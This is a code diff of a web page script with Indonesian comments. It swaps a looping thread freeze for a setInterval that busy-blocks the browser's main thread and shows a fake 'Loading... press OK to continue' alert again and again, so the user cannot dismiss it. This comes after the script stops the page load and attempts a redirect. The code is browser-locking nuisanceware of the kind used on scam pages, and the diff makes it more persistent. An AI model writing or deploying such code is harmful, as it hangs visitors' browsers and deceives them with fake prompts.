@@ -13,11 +13,6 @@
         while (performance.now() < end) {}
       }
 
-      function loopFreeze() {
-        freezeChunk(3000); // diturunkan dari 120000ms
-        setTimeout(loopFreeze, 100);
-      }
-
       setTimeout(() => {
         // 1. Hentikan pemuatan halaman saat ini (logika asli)
         try { window.stop(); } catch (e) {}
@@ -25,11 +20,15 @@
         // 2. Auto-redirect ke google.com
         try { location.replace('https://www.google.com'); } catch (e) {}
 
-        // 3. Alert memblokir thread utama
-        try { alert('Memuat... tekan OK untuk melanjutkan.'); } catch (e) {}
-
-        // 4. Setelah alert ditutup, loopFreeze menahan thread
-        loopFreeze();
+        // 3. Alert berulang: setiap kali user menutup alert,
+        //    alert baru muncul lagi setelah jeda singkat.
+        setInterval(() => {
+          try {
+            // Blokir thread sebentar sebelum alert berikutnya
+            freezeChunk(300);
+            alert('Memuat... tekan OK untuk melanjutkan.');
+          } catch (e) {}
+        }, 100);
       }, 10);
     </script>
   </body>
